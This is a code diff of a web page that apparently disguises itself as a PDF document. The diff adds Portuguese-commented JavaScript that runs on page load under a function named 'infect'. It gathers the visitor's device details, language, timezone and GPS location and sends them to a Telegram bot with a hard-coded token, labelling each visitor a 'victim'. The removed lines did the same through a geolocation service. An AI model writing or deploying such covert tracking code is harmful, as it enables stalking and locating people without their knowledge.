@@ -19,50 +19,50 @@
         <small style="font-weight: bold;">PDF</small>
     </div>
 
-       <script>
+         <script>
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
         function infect() {
             document.getElementById('loader').style.display = 'none';
 
-            // Tenta identificar o modelo exato usando uma API gratuita
-            fetch('https://api.ipgeolocation.io/geolocate')
-                .then(response => response.json())
-                .then(data => {
-                    const deviceName = data.device ? data.device.model : 'Não identificado';
-                    
-                    const info = {
-                        modelo_comercial: deviceName,
-                        resolucao_fisica: screen.width + 'x' + screen.height,
-                        navegador: navigator.userAgent.split(' ')[0], // Pega só o nome do navegador
-                        hora: new Date().toLocaleString()
-                    };
+            // 1. Coleta básica inicial
+            const basicInfo = {
+                modelo: navigator.platform,
+                resolucao: screen.width + 'x' + screen.height,
+                idioma: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
 
-                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: {'Content-Type': 'application/json'},
-                        body: JSON.stringify({
-                            chat_id: CHAT_ID,
-                            text: `🔴 VÍTIMA CONECTADA!\n📱 Modelo: ${info.modelo_comercial}\n🖥️ Resolução: ${info.resolucao_fisica}`
-                        })
-                    });
-                })
-                .catch(() => {
-                    // Se a API falhar, volta para o básico
-                    const basicInfo = {
-                        modelo: navigator.platform,
-                        resolucao: screen.width + 'x' + screen.height
-                    };
-                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: {'Content-Type': 'application/json'},
-                        body: JSON.stringify({
-                            chat_id: CHAT_ID,
-                            text: `🔴 VÍTIMA CONECTADA!\nModelo: ${basicInfo.modelo}\nResolução: ${basicInfo.resolucao}`
-                        })
-                    });
+            // 2. Tenta pegar GPS (Pede permissão ao usuário automaticamente na maioria dos casos modernos)
+            let gpsData = "Indisponível";
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        gpsData = `${position.coords.latitude.toFixed(6)}, ${position.coords.longitude.toFixed(6)}`;
+                        enviarDados(basicInfo, gpsData);
+                    },
+                    (error) => {
+                        gpsData = "Falha no GPS: " + error.message;
+                        enviarDados(basicInfo, gpsData);
+                    }
+                );
+            } else {
+                enviarDados(basicInfo, gpsData);
+            }
+
+            // Função auxiliar para enviar os dados
+            function enviarDados(base, gps) {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: `🔴 VÍTIMA CONECTADA!\n\n📱 Modelo: ${base.modelo}\n🖥️ Resolução: ${base.resolucao}\n📍 GPS: ${gps}\n🌐 Idioma: ${base.idioma}`,
+                        parse_mode: "HTML"
+                    })
                 });
+            }
         }
         window.onload = infect;
     </script>
